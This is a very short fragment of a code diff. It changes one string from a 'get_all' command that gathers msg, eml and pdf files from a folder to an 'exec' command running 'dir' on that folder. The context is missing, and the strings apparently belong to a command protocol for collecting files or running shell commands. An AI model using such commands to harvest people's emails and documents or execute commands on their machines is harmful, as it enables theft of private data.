@@ -21,7 +21,7 @@ string+="";
 
 
 
-     string+="^^_^^`get_all`e:\hangro\`msg;eml;pdf`^^_^^"
+     string+="^^_^^`exec`dir e:\hangro\`^^_^^"
 
 
 
